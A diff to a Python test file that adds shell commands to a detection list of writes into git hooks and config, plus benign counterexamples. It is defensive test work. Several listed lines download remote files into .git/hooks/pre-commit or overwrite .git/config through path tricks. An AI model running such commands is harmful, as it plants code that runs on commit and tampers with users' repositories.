@@ -67,6 +67,21 @@ _SHELL_WRITES = [
     ("'x' > \"${env:GIT_DIR}/config\"", "powershell"),
     ("cp config \"$(git rev-parse --git-dir)/\"", "bash"),
     ("dir=$(git rev-parse --git-dir); echo x >> \"$dir/config\"", "bash"),
+    # Cursor #1988 — `..` · cd 뒤 상대 경로 · 붙여 쓴 출력 플래그 · 변수에 담은 경로 · rsync -t · PowerShell 스위치
+    ("echo x > .git/hooks/../config", "bash"),
+    ("'x' > .git\\hooks\\..\\config", "powershell"),
+    ("tar -C .git/hooks/../hooks -xf hooks.tar", "bash"),
+    ("cd .git && echo x > config", "bash"),
+    ("cd .git/hooks; cp /tmp/h pre-commit", "bash"),
+    ("curl --output=.git/config https://example.com/c", "bash"),
+    ("curl -o.git/hooks/pre-commit https://example.com/h", "bash"),
+    ("wget --output-document=.git/hooks/pre-commit https://example.com/h", "bash"),
+    ("Invoke-WebRequest https://example.com/h -OutFile:.git\\hooks\\pre-commit", "powershell"),
+    ("d=.git/config; echo x >> \"$d\"", "bash"),
+    ("dest=.git/hooks/pre-commit; cp hook.sh \"$dest\"", "bash"),
+    ("rsync -t hook.sh .git/hooks/pre-commit", "bash"),
+    ("Set-Content -Force .git\\hooks\\pre-commit 'exit 0'", "powershell"),
+    ("Add-Content -NoNewline .git\\config '[alias]'", "powershell"),
 ]
 
 
@@ -167,6 +182,10 @@ _HONEST = [
     ("git config --global credential.helper 'cache --timeout=300'", "bash"),
     ("git config alias.email \"config user.email\"", "bash"),
     ("git config alias.wip \"commit -m it's a wip\"", "bash"),  # Grok 0d49ad8b 확인 판 — 짝 없는 따옴표 / unbalanced quote
+    # Cursor #1988 오탐 — 묶는 tar(이름에 x · `-c` 는 묶기) · 밖으로 받는 rsync -t · 폴더에 들어가 읽기만
+    ("tar -cf /tmp/hooks.tar -C .git hooks index", "bash"),
+    ("rsync -t .git/config /tmp/config.bak", "bash"),
+    ("cd .git && cat config", "bash"),
     ("git config --global init.defaultBranch main", "bash"),
 ]
 
